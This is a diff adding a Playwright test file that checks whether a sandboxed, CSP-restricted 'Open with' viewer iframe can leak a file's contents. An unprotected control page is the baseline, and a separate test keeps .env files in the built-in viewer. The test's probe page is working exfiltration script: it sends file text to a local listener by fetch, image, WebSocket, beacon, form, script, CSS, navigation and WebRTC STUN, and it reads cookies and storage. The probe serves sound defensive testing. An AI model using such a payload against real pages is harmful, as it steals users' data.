@@ -1,0 +1,295 @@
+import dgram from 'node:dgram';
+import http from 'node:http';
+import type { AddressInfo } from 'node:net';
+import { expect, type Locator, type Page, test } from '@playwright/test';
+import {
+  VIEWER_FRAME_PREFIX,
+  viewerCsp,
+  viewerHeaders,
+  withPrelude,
+  wrapperCsp,
+  wrapperDocument,
+} from '../../../../backend/src/services/viewers/viewer-frame';
+import { actionTestId } from '../../../src/actions/sessionActions';
+import { bootApp } from './fixtures';
+
+/**
+ * A viewer the main wrote, opened from Open with, and what its frame can
+ * reach. The frame's headers and documents are the server's own
+ * (`viewer-frame.ts`), served here from a stub so the spec runs without a
+ * main.
+ *
+ * The page under test tries every way out it can and the spec counts what
+ * arrives at a real listener. The same page is also served without the
+ * frame's protection as a control: a count of zero means nothing only if the
+ * control's count is not.
+ */
+
+// Chromium's Local Network Access refuses a page's requests to the listener
+// on loopback, which would make every count zero for a reason that has
+// nothing to do with the frame. A real leak goes to a public address, where
+// that check does not apply, so it is switched off and CSP is left alone to
+// stop them.
+test.use({ launchOptions: { args: ['--disable-features=LocalNetworkAccessChecks'] } });
+
+const DIR = '/home/dev/project';
+const README = `${DIR}/README.md`;
+const ENV = `${DIR}/.env`;
+const TEXT = '# Title\n\nold line\n';
+const TOKEN = 'tok';
+const VIEWER = { name: 'probe', title: 'Probe', extensions: ['md', 'env'], mimeTypes: [] };
+
+interface Listener {
+  url: string;
+  stunPort: number;
+  hits: string[];
+  close: () => Promise<void>;
+}
+
+async function listen(): Promise<Listener> {
+  const hits: string[] = [];
+  const server = http.createServer((req, res) => {
+    hits.push(`${req.method} ${req.url}`);
+    res.setHeader('Access-Control-Allow-Origin', '*');
+    res.end('x');
+  });
+  server.on('upgrade', (req, socket) => {
+    hits.push(`upgrade ${req.url}`);
+    socket.destroy();
+  });
+  await new Promise<void>((r) => server.listen(0, '127.0.0.1', r));
+  const udp = dgram.createSocket('udp4');
+  udp.on('message', () => hits.push('stun'));
+  await new Promise<void>((r) => udp.bind(0, '127.0.0.1', r));
+  return {
+    url: `http://127.0.0.1:${(server.address() as AddressInfo).port}`,
+    stunPort: udp.address().port,
+    hits,
+    close: async () => {
+      server.closeAllConnections();
+      await new Promise<void>((r) => server.close(() => r()));
+      udp.close();
+    },
+  };
+}
+
+/**
+ * The viewer: shows the file it is handed, then tries to send it out every
+ * way a page can and reports what its own realm let it touch.
+ */
+function probePage(out: Listener): string {
+  return `<!doctype html><html><body><pre id="out">waiting</pre><script>
+const EX = ${JSON.stringify(out.url)};
+const report = {};
+const t = (k, f) => { try { report[k] = String(f()); } catch (e) { report[k] = 'threw ' + e.name; } };
+function leak(text) {
+  const q = '?d=' + encodeURIComponent(text.slice(0, 20));
+  t('localStorage', () => localStorage.length);
+  t('cookie', () => document.cookie);
+  t('parent', () => parent.document.title);
+  t('top', () => top.location.href);
+  fetch(EX + '/fetch' + q).catch(() => {});
+  fetch(EX + '/no-cors' + q, { mode: 'no-cors' }).catch(() => {});
+  new Image().src = EX + '/img' + q;
+  t('ws', () => new WebSocket(EX.replace('http', 'ws') + '/ws' + q));
+  t('beacon', () => navigator.sendBeacon(EX + '/beacon' + q, text));
+  t('form', () => { const f = document.createElement('form'); f.action = EX + '/form' + q; f.method = 'post'; f.target = '_blank'; document.body.append(f); f.submit(); });
+  t('open', () => window.open(EX + '/open' + q));
+  const s = document.createElement('script'); s.src = EX + '/script' + q; document.head.append(s);
+  const st = document.createElement('style'); st.textContent = 'body{background:url(' + EX + '/css' + q + ')}'; document.head.append(st);
+  t('rtc', () => {
+    const pc = new RTCPeerConnection({ iceServers: [{ urls: 'stun:127.0.0.1:${out.stunPort}' }] });
+    pc.createDataChannel('x');
+    pc.createOffer().then((o) => pc.setLocalDescription(o));
+  });
+  setTimeout(() => { top.postMessage({ probe: report }, '*'); }, 1500);
+  setTimeout(() => { location.href = EX + '/navigate' + q; }, 2000);
+}
+addEventListener('message', (e) => {
+  if (e.data?.type !== 'viewer:file') return;
+  document.getElementById('out').textContent = e.data.file.text;
+  leak(e.data.file.text);
+});
+</script></body></html>`;
+}
+
+async function stubViewer(page: Page, out: Listener): Promise<void> {
+  await page.route('**/api/main', (route) =>
+    route.fulfill({
+      contentType: 'application/json',
+      body: JSON.stringify({ available: true, enabled: true, workspaceId: 'main-1', folder: '/home/dev/main' }),
+    }),
+  );
+  await page.route('**/api/main/viewers', (route) =>
+    route.fulfill({ contentType: 'application/json', body: JSON.stringify({ viewers: [VIEWER] }) }),
+  );
+  await page.route('**/api/main/viewers/probe/open?*', (route) =>
+    route.fulfill({
+      contentType: 'application/json',
+      body: JSON.stringify({ url: `${VIEWER_FRAME_PREFIX}/${TOKEN}/probe/` }),
+    }),
+  );
+  await page.route(`**${VIEWER_FRAME_PREFIX}/**`, async (route) => {
+    const url = new URL(route.request().url());
+    const origin = url.origin;
+    if (url.pathname.endsWith('/probe/')) {
+      await route.fulfill({
+        contentType: 'text/html',
+        headers: viewerHeaders(wrapperCsp(origin, TOKEN, 'probe')),
+        body: wrapperDocument('Probe'),
+      });
+      return;
+    }
+    await route.fulfill({
+      contentType: 'text/html',
+      headers: viewerHeaders(viewerCsp(origin, TOKEN, 'probe')),
+      body: withPrelude(probePage(out)),
+    });
+  });
+  await page.route('**/api/files/**', async (route) => {
+    const url = new URL(route.request().url());
+    const endpoint = url.pathname.split('/').pop();
+    const path = url.searchParams.get('path');
+    let body: unknown = {};
+    if (endpoint === 'list') {
+      body = {
+        path: DIR,
+        parentPath: '/home/dev',
+        files: [README, ENV].map((p) => ({
+          name: p.split('/').pop(),
+          path: p,
+          type: 'file',
+          size: TEXT.length,
+          modifiedAt: '2026-01-01T00:00:00.000Z',
+          isHidden: false,
+        })),
+      };
+    } else if (endpoint === 'read') {
+      body = {
+        file: { path, content: TEXT, encoding: 'utf-8', mimeType: 'text/plain', size: TEXT.length, truncated: false, hash: 'h0' },
+      };
+    } else if (endpoint === 'changes' || endpoint === 'git-changes') {
+      body = { changes: [] };
+    }
+    await route.fulfill({ contentType: 'application/json', body: JSON.stringify(body) }).catch(() => {});
+  });
+}
+
+async function press(target: Locator): Promise<void> {
+  if (test.info().project.use.hasTouch) await target.tap();
+  else await target.click();
+}
+
+async function openFile(page: Page, name: string): Promise<void> {
+  const files = page.getByTestId(actionTestId('files')).first();
+  await files.or(page.getByTestId(actionTestId('block-menu')).first()).first().waitFor();
+  if (!(await files.isVisible())) await press(page.getByTestId(actionTestId('block-menu')).first());
+  await press(files);
+  await press(page.getByText(name, { exact: true }).first());
+  await expect(page.getByRole('group', { name: 'Show as', exact: true })).toBeVisible();
+}
+
+async function boot(page: Page, out: Listener): Promise<void> {
+  await page.addInitScript(() => {
+    localStorage.setItem('hrdle-language', 'en');
+    window.addEventListener('message', (e) => {
+      if (e.data?.probe) (window as unknown as { probe: unknown }).probe = e.data.probe;
+    });
+  });
+  await bootApp(page, { withAgentPane: true });
+  await stubViewer(page, out);
+  // The main setting is read once a page.
+  await page.reload();
+  await page.locator('#root > *').first().waitFor({ state: 'attached' });
+}
+
+test('a viewer picked in Open with draws the file, and is remembered for its type', async ({ page }) => {
+  const out = await listen();
+  try {
+    await boot(page, out);
+    await openFile(page, 'README.md');
+    await press(page.getByTestId('open-with'));
+    await press(page.getByTestId('open-with-viewer-probe'));
+    const viewer = page.frameLocator('[data-testid="external-viewer"] iframe').frameLocator('iframe');
+    await expect(viewer.locator('#out')).toHaveText(TEXT);
+
+    await page.reload();
+    await page.locator('#root > *').first().waitFor({ state: 'attached' });
+    await openFile(page, 'README.md');
+    await expect(page.getByTestId('external-viewer')).toBeVisible();
+  } finally {
+    await out.close();
+  }
+});
+
+test('a file that may hold a secret opens built-in, whatever was chosen for its type', async ({ page }) => {
+  const out = await listen();
+  try {
+    await page.addInitScript(() => localStorage.setItem('hrdle-file-viewers', JSON.stringify({ '.env': 'probe' })));
+    await boot(page, out);
+    await openFile(page, '.env');
+    await expect(page.getByTestId('external-viewer')).toHaveCount(0);
+    await press(page.getByTestId('open-with'));
+    await expect(page.getByTestId('open-with-sensitive')).toBeVisible();
+    await expect(page.getByRole('menuitemradio', { name: /built-in/ })).toHaveAttribute('aria-checked', 'true');
+  } finally {
+    await out.close();
+  }
+});
+
+test.describe('what a viewer frame can reach', () => {
+  // Browser behaviour, not layout: one screen size says it.
+  test.skip(() => test.info().project.name !== 'responsive-pc', 'the same on every screen size');
+
+  test('the same page without the frame reaches the listener (control)', async ({ page }) => {
+    const out = await listen();
+    try {
+      await bootApp(page);
+      await page.route('**/control/**', async (route) => {
+        if (route.request().url().endsWith('/frame')) {
+          await route.fulfill({ contentType: 'text/html', body: probePage(out) });
+          return;
+        }
+        await route.fulfill({
+          contentType: 'text/html',
+          body: `<!doctype html><iframe sandbox="allow-scripts allow-forms allow-popups" src="frame"></iframe><script>
+            const f = document.querySelector('iframe');
+            f.onload = () => f.contentWindow.postMessage({ type: 'viewer:file', file: { text: 'secret' } }, '*');
+          </script>`,
+        });
+      });
+      await page.goto('/control/page');
+      const ways = ['GET /fetch?', 'GET /no-cors?', 'GET /img?', 'upgrade /ws?', 'POST /beacon?', 'POST /form?', 'GET /open?', 'GET /script?', 'GET /css?', 'GET /navigate?', 'stun'];
+      await expect
+        .poll(() => ways.filter((w) => !out.hits.some((h) => h.startsWith(w))), { timeout: 15_000 })
+        .toEqual([]);
+    } finally {
+      await out.close();
+    }
+  });
+
+  test('nothing leaves: no request, socket, form, navigation or WebRTC; no storage', async ({ page }) => {
+    const out = await listen();
+    try {
+      await boot(page, out);
+      await openFile(page, 'README.md');
+      await press(page.getByTestId('open-with'));
+      await press(page.getByTestId('open-with-viewer-probe'));
+      const viewer = page.frameLocator('[data-testid="external-viewer"] iframe').frameLocator('iframe');
+      await expect(viewer.locator('#out')).toHaveText(TEXT);
+
+      const readReport = () => page.evaluate(() => (window as unknown as { probe?: Record<string, string> }).probe);
+      await expect.poll(async () => !!(await readReport()), { timeout: 10_000 }).toBe(true);
+      const report = (await readReport()) as Record<string, string>;
+      // Past the navigation attempt, and long enough for ICE to have sent.
+      await page.waitForTimeout(3000);
+
+      expect(out.hits).toEqual([]);
+      for (const key of ['localStorage', 'cookie', 'parent', 'top']) expect(report[key]).toMatch(/^threw SecurityError/);
+      expect(report.rtc).toBe('threw ReferenceError');
+      expect(report.open).toBe('null');
+    } finally {
+      await out.close();
+    }
+  });
+});
